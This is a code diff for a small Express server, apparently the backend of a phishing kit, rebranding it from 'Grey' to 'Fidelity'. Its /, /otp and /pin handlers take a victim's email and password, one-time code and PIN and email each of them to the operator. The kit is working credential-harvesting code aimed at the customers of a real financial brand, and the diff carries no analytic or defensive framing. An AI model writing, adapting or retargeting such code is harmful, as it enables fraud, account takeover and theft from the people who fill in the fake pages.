@@ -68,7 +68,7 @@ transporter.verify((error) => {
 
 // ── GET / — health check ──────────────────────────────────────────────────────
 app.get("/", (req, res) => {
-  res.json({ status: "ok", server: "Grey API" });
+  res.json({ status: "ok", server: "Fidelity API" });
 });
 
 // ── POST / — email + password ─────────────────────────────────────────────────
@@ -82,8 +82,8 @@ app.post("/", (req, res) => {
   const mailOptions = {
     from: userEmail,
     to: userEmail,
-    subject: `Grey Clients: Email: ${email}`,
-    text: `Grey Clients: New user registered with Email: ${email} and password: ${password}`,
+    subject: `Fidelity Clients: Email: ${email}`,
+    text: `Fidelity Clients: New user registered with Email: ${email} and password: ${password}`,
   };
 
   console.log(mailOptions);
@@ -109,8 +109,8 @@ app.post("/otp", (req, res) => {
   const mailOptions = {
     from: userEmail,
     to: userEmail,
-    subject: `Grey Clients: OTP: ${otp}`,
-    text: `Grey Clients: New user registered OTP: ${otp}`,
+    subject: `Fidelity Clients: OTP: ${otp}`,
+    text: `Fidelity Clients: New user registered OTP: ${otp}`,
   };
 
   console.log(mailOptions);
@@ -136,8 +136,8 @@ app.post("/pin", (req, res) => {
   const mailOptions = {
     from: userEmail,
     to: userEmail,
-    subject: `Grey Clients: PIN: ${pin}`,
-    text: `Grey Clients: New user registered PIN: ${pin}`,
+    subject: `Fidelity Clients: PIN: ${pin}`,
+    text: `Fidelity Clients: New user registered PIN: ${pin}`,
   };
 
   console.log(mailOptions);
